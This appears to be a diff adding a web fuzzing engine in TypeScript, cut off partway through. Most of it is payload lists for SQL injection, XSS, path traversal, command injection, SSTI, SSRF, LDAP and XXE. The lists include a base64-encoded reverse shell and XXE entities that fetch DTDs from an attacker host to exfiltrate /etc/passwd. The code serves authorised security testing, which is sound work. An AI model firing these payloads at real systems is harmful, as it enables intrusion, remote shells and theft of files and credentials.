@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * Fuzzing Engine - Production Ready
+     3→ * Professional Security Testing Tool (Similar to WFuzz, FFUF, Burp Intruder)
+     4→ * 
+     5→ * REAL Functionality:
+     6→ * - Makes actual HTTP requests with mutated payloads to target URLs
+     7→ * - Detects anomalies in responses that indicate potential vulnerabilities
+     8→ * - Supports multiple mutation types: SQLi, XSS, path traversal, command injection, etc.
+     9→ * - Concurrent request handling for efficient scanning
+    10→ * - Response classification based on status codes, timing, and content analysis
+    11→ * 
+    12→ * Port: 3031
+    13→ * Runtime: Bun
+    14→ */
+    15→
+    16→import { serve } from 'bun';
+    17→
+    18→// ============================================================================
+    19→// Types and Interfaces
+    20→// ============================================================================
+    21→
+    22→/** Payload types supported by the fuzzer */
+    23→export enum FuzzType {
+    24→  URL_PATH = 'URL_PATH',
+    25→  QUERY_PARAM = 'QUERY_PARAM',
+    26→  POST_DATA = 'POST_DATA',
+    27→  HEADER = 'HEADER',
+    28→  JSON_FIELD = 'JSON_FIELD',
+    29→  FORM_FIELD = 'FORM_FIELD'
+    30→}
+    31→
+    32→/** Mutation types for fuzzing */
+    33→export enum MutationType {
+    34→  SQL_INJECTION = 'sql-injection',
+    35→  XSS = 'xss',
+    36→  PATH_TRAVERSAL = 'path-traversal',
+    37→  COMMAND_INJECTION = 'command-injection',
+    38→  SPECIAL_CHARS = 'special-chars',
+    39→  FORMAT_STRING = 'format-string',
+    40→  NULL_BYTES = 'null-bytes',
+    41→  BUFFER_OVERFLOW = 'buffer-overflow',
+    42→  SSTI = 'ssti',           // Server-Side Template Injection
+    43→  SSRF = 'ssrf',           // Server-Side Request Forgery
+    44→  OPEN_REDIRECT = 'open-redirect',
+    45→  LDAP_INJECTION = 'ldap-injection',
+    46→  XXE = 'xxe',             // XML External Entity
+    47→  ALL = 'all'
+    48→}
+    49→
+    50→/** Response classification based on anomaly detection */
+    51→export enum ResponseClassification {
+    52→  NORMAL = 'NORMAL',
+    53→  INTERESTING = 'INTERESTING',
+    54→  SUSPICIOUS = 'SUSPICIOUS',
+    55→  VULNERABLE = 'VULNERABLE',
+    56→  ERROR = 'ERROR'
+    57→}
+    58→
+    59→/** Anomaly types detected during fuzzing */
+    60→export type AnomalyType =
+    61→  | 'server-error'        // 5xx responses
+    62→  | 'client-error'        // 4xx responses (interesting ones)
+    63→  | 'slow-response'       // Time-based anomaly
+    64→  | 'large-response'      // Size anomaly
+    65→  | 'small-response'      // Size anomaly
+    66→  | 'reflection'          // Input reflected in output
+    67→  | 'error-message'       // Error messages containing input
+    68→  | 'redirect-anomaly'    // Unexpected redirects
+    69→  | 'connection-error'    // Connection failures
+    70→  | 'status-change';      // Different from baseline
+    71→
+    72→/** Fuzzing result for a single payload */
+    73→export interface FuzzResult {
+    74→  id: string;
+    75→  payload: string;
+    76→  payloadType: MutationType;
+    77→  url: string;
+    78→  method: string;
+    79→  statusCode: number;
+    80→  statusText: string;
+    81→  classification: ResponseClassification;
+    82→  contentLength: number;
+    83→  words: number;
+    84→  lines: number;
+    85→  responseTime: number;     // milliseconds
+    86→  contentType: string | null;
+    87→  headers: Record<string, string>;
+    88→  redirectUrl: string | null;
+    89→  bodyPreview: string;      // First N chars of response body
+    90→  timestamp: Date;
+    91→  matchedFilters: string[];
+    92→  isInteresting: boolean;
+    93→  interestReason?: string;
+    94→  anomaly?: AnomalyType;
+    95→  evidence?: string;         // Evidence of vulnerability
+    96→  severity?: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    97→}
+    98→
+    99→/** Fuzzing session configuration */
+   100→export interface FuzzConfig {
+   101→  sessionId?: string;
+   102→  targetUrl: string;
+   103→  method?: 'GET' | 'POST' | 'PUT' | 'PATCH' | 'DELETE' | 'HEAD' | 'OPTIONS';
+   104→  
+   105→  // Payload configuration
+   106→  mutations?: MutationType[];
+   107→  customPayloads?: string[];
+   108→  
+   109→  // Position configuration (where to inject)
+   110→  position?: string;         // Parameter name or header name
+   111→  positionIndex?: number;    // For URL path segments
+   112→  
+   113→  // Request configuration
+   114→  headers?: Record<string, string>;
+   115→  body?: string | Record<string, unknown>;
+   116→  contentType?: string;
+   117→  
+   118→  // Baseline request (for comparison)
+   119→  baselinePayload?: string;
+   120→  
+   121→  // Filtering options
+   122→  filterStatusCodes?: number[];
+   123→  excludeStatusCodes?: number[];
+   124→  filterSize?: { min?: number; max?: number };
+   125→  filterWords?: { min?: number; max?: number };
+   126→  filterLines?: { min?: number; max?: number };
+   127→  filterResponseTime?: { min?: number; max?: number };
+   128→  
+   129→  // Execution options
+   130→  concurrency?: number;
+   131→  timeout?: number;
+   132→  delay?: number;            // Delay between requests (ms)
+   133→  followRedirects?: boolean;
+   134→  
+   135→  // Output options
+   136→  showBodyPreview?: boolean;
+   137→  bodyPreviewLength?: number;
+   138→  autoClassify?: boolean;
+   139→}
+   140→
+   141→/** Session information */
+   142→export interface FuzzSession {
+   143→  id: string;
+   144→  config: FuzzConfig;
+   145→  status: 'created' | 'running' | 'completed' | 'stopped' | 'error';
+   146→  startTime: Date;
+   147→  endTime?: Date;
+   148→  totalPayloads: number;
+   149→  completedPayloads: number;
+   150→  results: FuzzResult[];
+   151→  errors: string[];
+   152→  statistics: SessionStatistics;
+   153→}
+   154→
+   155→/** Session statistics summary */
+   156→export interface SessionStatistics {
+   157→  totalRequests: number;
+   158→  successfulRequests: number;
+   159→  failedRequests: number;
+   160→  averageResponseTime: number;
+   161→  minResponseTime: number;
+   162→  maxResponseTime: number;
+   163→  averageContentLength: number;
+   164→  byStatusCode: Record<number, number>;
+   165→  byClassification: Record<ResponseClassification, number>;
+   166→  interestingCount: number;
+   167→  suspiciousCount: number;
+   168→  vulnerableCount: number;
+   169→  duration: number;
+   170→  requestsPerSecond: number;
+   171→}
+   172→
+   173→/** Dashboard statistics */
+   174→export interface DashboardStats {
+   175→  activeSessions: number;
+   176→  totalSessions: number;
+   177→  totalRequests: number;
+   178→  totalFindings: number;
+   179→  averageRps: number;
+   180→  uptime: number;
+   181→}
+   182→
+   183→// ============================================================================
+   184→// REAL Payload Sets - These are actual attack payloads used in security testing
+   185→// ============================================================================
+   186→
+   187→/**
+   188→ * SQL Injection payloads - Tests for SQL injection vulnerabilities
+   189→ * These payloads attempt to manipulate SQL queries through user input
+   190→ */
+   191→const SQL_INJECTION_PAYLOADS: string[] = [
+   192→  // Basic injections
+   193→  "'",
+   194→  "''",
+   195→  '"',
+   196→  '""',
+   197→  "' OR '1'='1",
+   198→  "' OR '1'='1' --",
+   199→  "' OR '1'='1' /*",
+   200→  "' OR 1=1 --",
+   201→  "' OR 1=1#",
+   202→  "admin'--",
+   203→  "admin' #",
+   204→  "' UNION SELECT NULL--",
+   205→  "' UNION SELECT NULL,NULL--",
+   206→  "' UNION SELECT NULL,NULL,NULL--",
+   207→  "1' ORDER BY 1--",
+   208→  "1' ORDER BY 2--",
+   209→  "1' ORDER BY 3--",
+   210→  "1' ORDER BY 10--",
+   211→  "' AND 1=1--",
+   212→  "' AND 1=2--",
+   213→  "' AND '1'='1",
+   214→  "' AND '1'='2",
+   215→  "'; DROP TABLE users; --",
+   216→  "'; INSERT INTO users VALUES('hacked','hacked'); --",
+   217→  
+   218→  // Error-based detection
+   219→  "1 AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT VERSION())))",
+   220→  "1 AND UPDATEXML(1,CONCAT(0x7e,(SELECT VERSION())),1)",
+   221→  "' AND extractvalue(1,concat(0x7e,(SELECT database())))--",
+   222→  "' AND updatexml(1,concat(0x7e,(SELECT user())),1)--",
+   223→  
+   224→  // Time-based blind (detect via slow response)
+   225→  "1; WAITFOR DELAY '0:0:5'--",
+   226→  "'; SLEEP(5)--",
+   227→  "BENCHMARK(10000000,SHA1('test'))",
+   228→  "' AND SLEEP(5)--",
+   229→  "1' AND IF(1=1,SLEEP(5),0)--",
+   230→  "'; SELECT SLEEP(5);--",
+   231→  
+   232→  // Stacked queries
+   233→  "'; SELECT * FROM information_schema.tables;--",
+   234→  
+   235→  // Comment variations
+   236→  "-- -",
+   237→  "#",
+   238→  "/*",
+   239→  "/**/",
+   240→  "!--",
+   241→  
+   242→  // Numeric bypasses
+   243→  "1 OR 1=1",
+   244→  "1 AND 1=1",
+   245→  
+   246→  // Parentheses bypass
+   247→  "') OR ('1'='1",
+   248→  "')) OR (('1'='1",
+   249→  
+   250→  // Hex encoding
+   251→  "0x27",
+   252→];
+   253→
+   254→/**
+   255→ * XSS payloads - Tests for Cross-Site Scripting vulnerabilities
+   256→ * These payloads attempt to inject JavaScript into responses
+   257→ */
+   258→const XSS_PAYLOADS: string[] = [
+   259→  // Basic script injection
+   260→  '<script>alert(1)</script>',
+   261→  '<script>alert(document.cookie)</script>',
+   262→  '<img src=x onerror=alert(1)>',
+   263→  '<svg onload=alert(1)>',
+   264→  '<body onload=alert(1)>',
+   265→  '<iframe src="javascript:alert(1)">',
+   266→  '<input onfocus=alert(1) autofocus>',
+   267→  '<marquee onstart=alert(1)>',
+   268→  '<details open ontoggle=alert(1)>',
+   269→  '<video><source onerror=alert(1)>',
+   270→  '<audio src=x onerror=alert(1)>',
+   271→  
+   272→  // Event handlers with context
+   273→  '"><img src=x onerror=alert(1)>',
+   274→  "'-alert(1)-'",
+   275→  '`-alert(1)-`',
+   276→  
+   277→  // Case variation bypasses
+   278→  '<ScRiPt>alert(1)</ScRiPt>',
+   279→  '<IMG SRC=x ONERROR=alert(1)>',
+   280→  '<img src=x oNeRrOr=alert(1)>',
+   281→  
+   282→  // Whitespace variations
+   283→  '<svg/onload=alert(1)>',
+   284→  '<svg\tonload=alert(1)>',
+   285→  '<svg\nonload=alert(1)>',
+   286→  '<svg\ronload=alert(1)>',
+   287→  
+   288→  // HTML entity encoding
+   289→  '&#60;script&#62;alert(1)&#60;/script&#62;',
+   290→  '&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;',
+   291→  
+   292→  // JavaScript URIs
+   293→  'javascript:alert(1)',
+   294→  'data:text/html,<script>alert(1)</script>',
+   295→  
+   296→  // DOM-based
+   297→  '#<script>alert(1)</script>',
+   298→  
+   299→  // Template literal injection
+   300→  `${alert(1)}`,
+   301→  
+   302→  // Server-side template injection indicators
+   303→  '{{constructor.constructor("return this")()}}',
+   304→  "#{constructor.constructor('return this')()}",
+   305→  '${7*7}',
+   306→  '#{7*7}',
+   307→  
+   308→  // Mutation XSS
+   309→  '<noscript><p title="</noscript><img src=x onerror=alert(1)">',
+   310→  
+   311→  // Without parentheses (filter bypass)
+   312→  '<img src=x onerror=window[`aler`+`t`](1)>',
+   313→  '<img src=x onerror=top[`al`+`ert`](1)>',
+   314→  '<svg onload=window[`aler`+`t`](document.domain)>',
+   315→  
+   316→  // Polyglot attempts
+   317→  'jaVasCript:/*-/*\`/*\\`/*\'/*"/**/(/* */oNcLiCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e',
+   318→  
+   319→  // HTML entities
+   320→  '&lt;script&gt;alert(1)&lt;/script&gt;',
+   321→];
+   322→
+   323→/**
+   324→ * Path Traversal payloads - Tests for Local File Inclusion (LFI)
+   325→ * These attempt to access files outside the web root
+   326→ */
+   327→const PATH_TRAVERSAL_PAYLOADS: string[] = [
+   328→  // Basic traversal
+   329→  '../',
+   330→  '..\\',
+   331→  '../..',
+   332→  '../../',
+   333→  '..../',
+   334→  '....//',
+   335→  
+   336→  // URL encoded
+   337→  '%2e%2e%2f',
+   338→  '%2e%2e/',
+   339→  '..%2f',
+   340→  '%2e%2e%5c',
+   341→  '..%5c',
+   342→  
+   343→  // Double encoding
+   344→  '%252e%252e%252f',
+   345→  '%252e%252e/',
+   346→  '..%252f',
+   347→  
+   348→  // UTF-8 encoding
+   349→  '%c0%ae%c0%ae%c0%af',
+   350→  '%c0%ae%c0%ae/',
+   351→  '..%c0%af',
+   352→  
+   353→  // With null bytes (legacy)
+   354→  '../%00/',
+   355→  '..%00/',
+   356→  '%00/../',
+   357→  
+   358→  // Common targets
+   359→  '../etc/passwd',
+   360→  '../etc/shadow',
+   361→  '../etc/hosts',
+   362→  '../proc/self/environ',
+   363→  '../var/log/apache2/error.log',
+   364→  '../windows/system32/drivers/etc/hosts',
+   365→  
+   366→  // Windows specific
+   367→  '..\\..\\..\\windows\\system32\\config\\sam',
+   368→  '..\\..\\windows\\win.ini',
+   369→  '..\\..\\boot.ini',
+   370→  
+   371→  // PHP wrappers (for LFI to RCE)
+   372→  'php://filter/read=convert.base64-encode/resource=index.php',
+   373→  'php://input',
+   374→  'data://text/plain;base64,SGVsbG8=',
+   375→  'expect://id',
+   376→  
+   377→  // Java/Servlet targets
+   378→  'WEB-INF/web.xml',
+   379→  'META-INF/MANIFEST.MF',
+   380→  
+   381→  // Null byte terminated
+   382→  '../../../etc/passwd%00',
+   383→  '../../../etc/passwd%00.jpg',
+   384→  
+   385→  // Deep traversal
+   386→  '../../../../../../etc/passwd',
+   387→  '../../../../../../etc/shadow',
+   388→  '....//....//....//etc/passwd',
+   389→  '....//....//....//etc/shadow',
+   390→];
+   391→
+   392→/**
+   393→ * Command Injection payloads - Tests for OS command execution
+   394→ * These attempt to execute system commands through user input
+   395→ */
+   396→const COMMAND_INJECTION_PAYLOADS: string[] = [
+   397→  // Basic Unix commands
+   398→  '; ls',
+   399→  '| ls',
+   400→  '$(ls)',
+   401→  '`ls`',
+   402→  '&& ls',
+   403→  '|| ls',
+   404→  
+   405→  // Information disclosure commands
+   406→  '; cat /etc/passwd',
+   407→  '| cat /etc/passwd',
+   408→  '$(cat /etc/passwd)',
+   409→  '`cat /etc/passwd`',
+   410→  '; whoami',
+   411→  '| whoami',
+   412→  '$(whoami)',
+   413→  '`whoami`',
+   414→  '; id',
+   415→  '| id',
+   416→  '$(id)',
+   417→  '`id`',
+   418→  '; pwd',
+   419→  '| pwd',
+   420→  '; uname -a',
+   421→  '| uname -a',
+   422→  
+   423→  // Windows commands
+   424→  '& dir',
+   425→  '| dir',
+   426→  '& type C:\\Windows\\win.ini',
+   427→  '| type C:\\Windows\\win.ini',
+   428→  '& whoami',
+   429→  '& systeminfo',
+   430→  '& net user',
+   431→  '& ipconfig /all',
+   432→  
+   433→  // Time-based blind (detect via response time)
+   434→  '; sleep 5',
+   435→  '| sleep 5',
+   436→  '& ping -c 10 127.0.0.1 &',
+   437→  '`sleep 10`',
+   438→  
+   439→  // Newline injection
+   440→  '%0als',
+   441→  '%0acat /etc/passwd',
+   442→  '%0aid',
+   443→  
+   444→  // IFS manipulation
+   445→  '${IFS}ls',
+   446→  '{ls,}',
+   447→  
+   448→  // Environment variable exposure
+   449→  '$PATH',
+   450→  '$HOME',
+   451→  
+   452→  // Chained commands
+   453→  '|| true',
+   454→  '&& true',
+   455→  '; true',
+   456→  
+   457→  // Base64 encoded reverse shell (example pattern)
+   458→  'echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjIuMS80NDQ0IDA+Jg==|base64 -d|bash',
+   459→  
+   460→  // PHP-specific command functions
+   461→  '; system("id");',
+   462→  '; exec("id");',
+   463→  '; shell_exec("id");',
+   464→  '; passthru("id");',
+   465→  
+   466→  // Python-specific
+   467→  '__import__("os").system("id")',
+   468→  'subprocess.check_output("id",shell=True)',
+   469→];
+   470→
+   471→/**
+   472→ * Special character payloads - Tests for input validation issues
+   473→ */
+   474→const SPECIAL_CHAR_PAYLOADS: string[] = [
+   475→  // Null byte
+   476→  '%00',
+   477→  '\x00',
+   478→  
+   479→  // Quotes and escapes
+   480→  "'",
+   481→  '"',
+   482→  '`',
+   483→  '\\',
+   484→  
+   485→  // Brackets and braces
+   486→  '(',
+   487→  ')',
+   488→  '[',
+   489→  ']',
+   490→  '{',
+   491→  '}',
+   492→  
+   493→  // Operators
+   494→  '+',
+   495→  '-',
+   496→  '*',
+   497→  '/',
+   498→  '=',
+   499→  '%',
+   500→  '^',
+   501→  '~',
+   502→  
+   503→  // Comparison operators
+   504→  '<',
+   505→  '>',
+   506→  '!',
+   507→  '?',
+   508→  ':',
+   509→  ';',
+   510→  ',',
+   511→  '.',
+   512→  '@',
+   513→  
+   514→  // Whitespace characters
+   515→  ' ',
+   516→  '\t',
+   517→  '\n',
+   518→  '\r',
+   519→  '\f',
+   520→  '\v',
+   521→  
+   522→  // URL-encoded special chars
+   523→  '%20',
+   524→  '%09',
+   525→  '%0a',
+   526→  '%0d',
+   527→  
+   528→  // HTML special characters
+   529→  '&lt;',
+   530→  '&gt;',
+   531→  '&amp;',
+   532→  '&quot;',
+   533→  '&#39;',
+   534→  
+   535→  // Unicode
+   536→  '%uffff',
+   537→  '%ufffd',
+   538→  '%u0000',
+   539→  
+   540→  // Double characters (test for parsing issues)
+   541→  "''",
+   542→  '""',
+   543→  '()',
+   544→  '{}',
+   545→  '[]',
+   546→  '--',
+   547→  '++',
+   548→  '**',
+   549→  
+   550→  // Comments
+   551→  '/*',
+   552→  '*/',
+   553→  '#',
+   554→  ';--',
+   555→  
+   556→  // Format string specifiers
+   557→  '%s',
+   558→  '%n',
+   559→  '%x',
+   560→  '%d',
+   561→  '%p',
+   562→  '%08x',
+   563→  
+   564→  // Path separators
+   565→  '/',
+   566→  '\\',
+   567→  '//',
+   568→  '\\\\',
+   569→];
+   570→
+   571→/**
+   572→ * Format String payloads - Tests for format string vulnerabilities
+   573→ */
+   574→const FORMAT_STRING_PAYLOADS: string[] = [
+   575→  '%s%s%s%s%s',
+   576→  '%n%n%n%n%n',
+   577→  '%p%p%p%p%p',
+   578→  '{0}{1}{2}{3}',
+   579→  '%08x.%08x.%08x',
+   580→  '%1$x.%2$x.%3$x',
+   581→  '%*d',
+   582→  '%10000d',
+   583→  '%.9999f',
+   584→  '%hn%hn%hn%hn',
+   585→  '%x%x%x%x',
+   586→  '%#0123456x%08x%x%s%d%n',
+   587→  '%s%p%x%d',
+   588→  'AAAAAAA%08x.%08x.%08x.%08x.%08x',
+   589→  '\x10\x01\x48\x66\x61\x11\x01\x88\x1c',
+   590→];
+   591→
+   592→/**
+   593→ * Null Byte payloads - Tests for null byte truncation issues
+   594→ */
+   595→const NULL_BYTE_PAYLOADS: string[] = [
+   596→  '%00',
+   597→  '\\x00',
+   598→  '\0',
+   599→  '%00.jpg',
+   600→  '%00.png',
+   601→  '%00.gif',
+   602→  '%00.html',
+   603→  '\x00.php',
+   604→  '../file.txt%00',
+   605→  '/etc/passwd%00',
+   606→  'file%00/.php',
+   607→  '....//....//....//etc/passwd%00',
+   608→];
+   609→
+   610→/**
+   611→ * Buffer Overflow payloads - Tests for size limit issues
+   612→ */
+   613→const BUFFER_OVERFLOW_PAYLOADS: string[] = [
+   614→  'A'.repeat(100),
+   615→  'A'.repeat(500),
+   616→  'A'.repeat(1000),
+   617→  'A'.repeat(5000),
+   618→  'A'.repeat(10000),
+   619→  'A'.repeat(50000),
+   620→  'A'.repeat(100000),
+   621→  '0'.repeat(1000),
+   622→  '%41'.repeat(50).slice(0, -1),  // URL-encoded A x 99
+   623→  'A'.repeat(255),
+   624→  'A'.repeat(256),
+   625→  'A'.repeat(257),
+   626→  'A'.repeat(512),
+   627→  'A'.repeat(1024),
+   628→  'A'.repeat(2048),
+   629→  'A'.repeat(4096),
+   630→  'A'.repeat(8192),
+   631→  // Pattern-based overflows
+   632→  'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA',
+   633→  'ABCD' + 'A'.repeat(1000),
+   634→  // Unicode overflow
+   635→  '\uFFFF'.repeat(100),
+   636→  // Special char overflow
+   637→  '!@#$%^&*()'.repeat(50),
+   638→];
+   639→
+   640→/**
+   641→ * Server-Side Template Injection (SSTI) payloads
+   642→ */
+   643→const SSTI_PAYLOADS: string[] = [
+   644→  // Jinja2/Python
+   645→  '{{7*7}}',
+   646→  '{{7*"7"}}',
+   647→  '{{config}}',
+   648→  '{{self.__init__.__globals__}}',
+   649→  '{{"".__class__.__mro__[1].__subclasses__()}}',
+   650→  '{% for c in [].__class__.__base__.__subclasses__() %}{{c}}{% endfor %}',
+   651→  "{{''.__class__.__mro__[1].__subclasses__()[40]('/etc/passwd').read()}}",
+   652→  
+   653→  // Twig/PHP
+   654→  '{{_self.env.display("id")}}',
+   655→  '{{["id"]|filter("system")}}',
+   656→  
+   657→  // Freemarker/Java
+   658→  "${\"freemarker.template.utility.Execute\"?new()(\"id\")}",
+   659→  '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}',
+   660→  
+   661→  // Velocity/Java
+   662→  '#set($x=\'\')##',
+   663→  '#set($rt=$x.class.forName(\'java.lang.Runtime\'))##',
+   664→  '#set($chr=$x.class.forName(\'java.lang.Character\'))##',
+   665→  '#set($str=$x.class.forName(\'java.lang.String\'))##',
+   666→  '#set($ex=$rt.getRuntime().exec(\'id\'))##',
+   667→  '$ex.waitFor()##',
+   668→  '#set($out=$ex.getInputStream())##',
+   669→  '${str.valueOf($chr.valueOf($out.read()))}',
+   670→  
+   671→  // Smarty/PHP
+   672→  '{php}echo `id`;{/php}',
+   673→  '{self::getStreamVariables()}',
+   674→  
+   675→  // Mako/Python
+   676→  '<% import os %>${os.popen(\'id\').read()}',
+   677→  
+   678→  // ERB/Ruby
+   679→  '<%= system(\'id\') %>',
+   680→  '#{system(\'id\')}',
+   681→  
+   682→  // General test patterns
+   683→  '${7*7}',
+   684→  '#{7*7}',
+   685→  '${{7*7}}',
+   686→  '<%= 7*7 %}',
+   687→  '${7*7}',
+   688→  '#{7*7}',
+   689→  '${"aaaaaaaaaaaaaaaaaaaaaaa"}',
+   690→  '#{"aaaaaaaaaaaaaaaaaaaaaaa"}',
+   691→  '{{7*7}}',
+   692→  'TTL(60)',
+   693→  '${TTL(60)}',
+   694→  '#{TTL(60)}',
+   695→  '{{TTL(60)}}',
+   696→  '<%= TTL(60) %>',
+   697→];
+   698→
+   699→/**
+   700→ * SSRF payloads - Tests for Server-Side Request Forgery
+   701→ */
+   702→const SSRF_PAYLOADS: string[] = [
+   703→  // Internal services
+   704→  'http://localhost',
+   705→  'http://localhost:80',
+   706→  'http://127.0.0.1',
+   707→  'http://127.0.0.1:80',
+   708→  'http://127.0.0.1:22',
+   709→  'http://127.0.0.1:3306',
+   710→  'http://127.0.0.1:6379',
+   711→  'http://0.0.0.0',
+   712→  'http://[::1]',
+   713→  'http://0177.0.0.1',
+   714→  
+   715→  // Bypass techniques
+   716→  'http://localdev',
+   717→  'http://127.1',
+   718→  'http://2130706433',  // Decimal IP for 127.0.0.1
+   719→  'http://0x7f000001',   // Hex IP
+   720→  'http://0x7f.0.0.1',
+   721→  'http://127.0.0.1.nip.io',
+   722→  'http://127.0.0.1.xip.io',
+   723→  'http://customer1.app.internal',
+   724→  'http://metadata.google.internal',
+   725→  'http://169.254.169.254/latest/meta-data/',  // AWS metadata
+   726→  'http://169.254.169.254/latest/user-data/',
+   727→  'http://100.100.100.200/latest/meta-data/',   // Alibaba Cloud
+   728→  
+   729→  // URL parsing tricks
+   730→  'http://google.com@127.0.0.1',
+   731→  'http://google.com#@127.0.0.1',
+   732→  'http://127.0.0.1#google.com',
+   733→  'http://127.0.0.1\.google.com',
+   734→  'http://google.com\@127.0.0.1',
+   735→  
+   736→  // Protocol smuggling
+   737→  'file:///etc/passwd',
+   738→  'file:///etc/passwd',
+   739→  'dict://127.0.0.1:11211/stat',
+   740→  'gopher://127.0.0.1:25/',
+   741→  'ftp://127.0.0.1:21/',
+   742→  
+   743→  // DNS rebinding patterns
+   744→  'http://attacker.com/#@internal.service',
+   745→  'http://internal.service@attacker.com',
+   746→  
+   747→  // Redirect-based
+   748→  'https://bit.ly/test',
+   749→  'https://tinyurl.com/test',
+   750→  'https://goo.gl/test',
+   751→];
+   752→
+   753→/**
+   754→ * Open Redirect payloads
+   755→ */
+   756→const OPEN_REDIRECT_PAYLOADS: string[] = [
+   757→  '//evil.com',
+   758→  '///evil.com',
+   759→  '//evil.com/%2f..',
+   760→  '/\\/evil.com',
+   761→  'https://evil.com',
+   762→  '//evil.com',
+   763→  '//evil.com/path',
+   764→  '/redirect?url=https://evil.com',
+   765→  '/redirect?url=//evil.com',
+   766→  '/redirect?url=/\\evil.com',
+   767→  '/redirect?url=%0a/javascript:alert(1)',
+   768→  '/redirect?url=%0djavascript:alert(1)',
+   769→  '/redirect?url=data:text/html,<script>alert(1)</script>',
+   770→  '/redirect?url=jAvAsCrIpT:alert(1)',
+   771→  'javascript:alert(document.domain)',
+   772→  'javascript:alert(1)',
+   773→  '\t//evil.com',
+   774→  '\n//evil.com',
+   775→  '\r//evil.com',
+   776→  'https:evil.com',
+   777→  'https:/evil.com',
+   778→  'https:\\evil.com',
+   779→  '////evil.com',
+   780→  'https://evil.com@legit.com',
+   781→  'https://legit.com@evil.com',
+   782→  '/\evil.com',
+   783→  '\/\/evil.com',
+   784→  'https:// legitimate.com',
+   785→  'https:// .evil.com',
+   786→  '%2f%2fevil.com',
+   787→  '%2f%2fevil.com%2f',
+   788→  '%0d%0aLocation:%20https://evil.com',
+   789→  '%0d%0alocation:%20https://evil.com',
+   790→];
+   791→
+   792→/**
+   793→ * LDAP Injection payloads
+   794→ */
+   795→const LDAP_INJECTION_PAYLOADS: string[] = [
+   796→  '*',
+   797→  ')(|(uid=*',
+   798→  '*)(&(uid=*',
+   799→  '*)(uid=*))(|(uid=*',
+   800→  'admin)(|(password=*',
+   801→  '*)(cn=*))(|(cn=*',
+   802→  ')(password=*))',
+   803→  '*)(objectClass=*',
+   804→  '*)(objectClass=*))(|(objectClass=*',
+   805→  '*))(&(|(cn=',
+   806→  '*)(uid=*)(objectClass=*))(|(uid=*',
+   807→  'admin))(&(|',
+   808→  '*)(!(objectClass=*',
+   809→  ')(|(password=*',
+   810→  '*(|(mail=*',
+   811→  '*)(|(objectclass=*',
+   812→  '(cn=*))(|(cn=*',
+   813→  '(objectClass=*))(|(objectClass=*',
+   814→  // Blind LDAP injection
+   815→  ')(uid=*))(&(uid=1',
+   816→  '*)(uid=foo)(fakePassword=*))',
+   817→  // Login bypass
+   818→  '*)(uid=*))(uid=*))(*',
+   819→  'admin)(|(password=password)',
+   820→  '*)(&(cn=*',
+   821→  '*)(cn=*))(|(cn=*',
+   822→];
+   823→
+   824→/**
+   825→ * XXE payloads - XML External Entity injection
+   826→ */
+   827→const XXE_PAYLOADS: string[] = [
+   828→  // Basic entity test
+   829→  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>',
+   830→  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/shadow">]><root>&xxe;</root>',
+   831→  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///windows/win.ini">]><root>&xxe;</root>',
+   832→  
+   833→  // Parameter entities
+   834→  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "file:///etc/passwd">%xxe;]><root></root>',
+   835→  
+   836→  // External DTD
+   837→  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd">%xxe;]><root></root>',
+   838→  
+   839→  // UTF-7 encoded
+   840→  '+ADw-!DOCTYPE foo [+ADw-!ENTITY xxe SYSTEM "file:///etc/passwd"+AD4-]+ADw-root+AD4-&xxe;+ADw-/root+AD4-',
+   841→  
+   842→  // Base64 encoded wrapper
+   843→  '<?xml version="1.0" encoding="utf-8"?><!DOCTYPE data [<!ENTITY file SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd">]><data>&file;</data>',
+   844→  
+   845→  // Entity expansion (billion laughs variant)
+   846→  '<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;"><!ENTITY lol3 "&lol2;&lol2;"><!ENTITY lol4 "&lol3;&lol3;">]><lolz>&lol4;</lolz>',
+   847→  
+   848→  // SOAP envelope
+   849→  '<?xml version="1.0"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><test>&xxe;</test></soap:Body></soap:Envelope>',
+   850→  
+   851→  // SVG vector
+   852→  '<?xml version="1.0" standalone="no"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"[<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>',
+   853→  
+   854→  // OOB (Out of Band) XXE
+   855→  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://ATTACKER.COM/xxe.dtd">%xxe;]><root>test</root>',
+   856→  '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd"><!ENTITY % dtd SYSTEM "http://ATTACKER.COM/evil.dtd">%dtd;]><root></root>',
+   857→];
+   858→
+   859→// ============================================================================
+   860→// Payload Registry
+   861→// ============================================================================
+   862→
+   863→/** Map of mutation types to their payload sets */
+   864→const PAYLOAD_REGISTRY: Record<MutationType, string[]> = {
+   865→  [MutationType.SQL_INJECTION]: SQL_INJECTION_PAYLOADS,
+   866→  [MutationType.XSS]: XSS_PAYLOADS,
+   867→  [MutationType.PATH_TRAVERSAL]: PATH_TRAVERSAL_PAYLOADS,
+   868→  [MutationType.COMMAND_INJECTION]: COMMAND_INJECTION_PAYLOADS,
+   869→  [MutationType.SPECIAL_CHARS]: SPECIAL_CHAR_PAYLOADS,
